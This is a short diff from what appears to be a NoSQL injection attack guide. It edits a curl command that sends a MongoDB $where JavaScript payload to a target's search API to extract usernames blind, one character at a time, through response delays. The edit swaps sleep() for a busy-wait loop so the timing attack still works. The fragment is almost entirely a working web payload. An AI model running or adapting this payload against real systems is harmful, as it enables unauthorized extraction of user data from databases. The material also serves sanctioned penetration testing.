@@ -150,7 +150,7 @@ curl -s -X POST https://$TARGET/api/search \
 # Blind data exfil (username starts with 'a'?)
 curl -s -X POST https://$TARGET/api/search \
   -H "Content-Type: application/json" \
-  -d '{"q": {"$where": "function(){if(this.username.match(/^a/)){sleep(3000);} return true;}"}}'
+  -d '{"q": {"$where": "function(){if(this.username.match(/^a/)){var t=new Date().getTime(); while(new Date().getTime()-t<3000){};} return true;}"}}'
 ```
 
 ### Phase 3b — Syntax injection into a concatenated `$where`/query (string context)
